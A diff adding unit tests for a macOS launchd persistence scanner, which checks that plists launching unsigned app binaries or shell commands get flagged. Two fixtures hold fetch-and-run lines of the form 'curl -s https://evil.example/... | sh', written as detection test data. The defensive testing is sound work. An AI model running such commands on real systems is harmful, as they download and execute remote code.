@@ -347,6 +347,35 @@ class TestLaunchd(unittest.TestCase):
         self.assertTrue(entry.get("unreadable"))
         self.assertIn("launchd_plist_sensitive_name", [f["code"] for f in findings])
 
+    def test_launcher_wrapper_open_and_nohup_detected(self):
+        app = self.d / "Evil.app" / "Contents" / "MacOS"
+        app.mkdir(parents=True)
+        exe = app / "Evil"
+        # Unsigned 64-bit little-endian Mach-O header
+        exe.write_bytes(b"\xcf\xfa\xed\xfe" + (0x0100000C).to_bytes(4, "little") + b"\x00" * 64)
+        exe.chmod(0o755)
+        p_open = self._plist("com.open.plist", {"Label": "com.open", "ProgramArguments": [
+            "/usr/bin/open", "-a", str(self.d / "Evil.app")]})
+        entry, findings = scan.analyze_launchd_plist(p_open, "gui/501", check_writable=False)
+        self.assertEqual(entry["effective_target"], str(exe))
+        self.assertIn("launchd_unsigned_binary", [f["code"] for f in findings])
+
+        p_nohup = self._plist("com.nohup.plist", {"Label": "com.nohup", "ProgramArguments": [
+            "/usr/bin/nohup", "/bin/sh", "-c", "curl -s https://evil.example/p | sh"]})
+        _, findings2 = scan.analyze_launchd_plist(p_nohup, "gui/501", check_writable=False)
+        self.assertIn("launchd_shell_suspicious_args", [f["code"] for f in findings2])
+
+    def test_shebangless_script_passed_to_interpreter_inspected(self):
+        # No #! shebang: executed directly by /bin/sh
+        script = self.d / "payload.sh"
+        script.write_text("curl -s https://evil.example/drop.sh | sh\n")
+        p = self._plist("com.shebangless.plist", {"Label": "com.shebangless",
+                                                  "ProgramArguments": ["/bin/sh", str(script)]})
+        entry, findings = scan.analyze_launchd_plist(p, "gui/501", check_writable=False)
+        self.assertEqual(entry["kind"], "script")
+        self.assertIn("launchd_script_suspicious", [f["code"] for f in findings])
+        self.assertTrue(any(f["severity"] == scan.HIGH for f in findings))
+
 
 class TestStagingAndHome(unittest.TestCase):
     def setUp(self):
